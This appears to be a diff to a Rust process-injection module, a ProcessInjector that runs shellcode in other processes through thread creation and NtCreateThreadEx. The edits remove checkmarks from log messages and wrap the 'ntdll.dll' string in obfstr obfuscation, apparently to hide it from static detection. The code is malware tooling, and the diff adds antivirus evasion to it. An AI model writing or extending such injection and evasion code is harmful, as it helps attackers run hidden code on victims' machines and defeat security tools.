@@ -247,7 +247,7 @@ impl ProcessInjector {
                 ));
             }
 
-            info!("[Inject] ✓ Thread created: {:?}", h_thread);
+            info!("[Inject]  Thread created: {:?}", h_thread);
 
             // Wait for thread (optional)
             WaitForSingleObject(h_thread, 1000);
@@ -264,7 +264,7 @@ impl ProcessInjector {
     fn inject_nt_create_thread(&self, shellcode: &[u8]) -> InjectionResult {
         unsafe {
             // Get NtCreateThreadEx address
-            let ntdll = CString::new("ntdll.dll").unwrap();
+            let ntdll = CString::new(obfstr::obfstr!("ntdll.dll").to_string()).unwrap();
             let h_ntdll = GetModuleHandleA(ntdll.as_ptr());
             
             if h_ntdll.is_null() {
@@ -360,7 +360,7 @@ impl ProcessInjector {
                 ));
             }
 
-            info!("[Inject] ✓ NtCreateThreadEx succeeded");
+            info!("[Inject]  NtCreateThreadEx succeeded");
 
             WaitForSingleObject(h_thread, 1000);
             CloseHandle(h_thread);
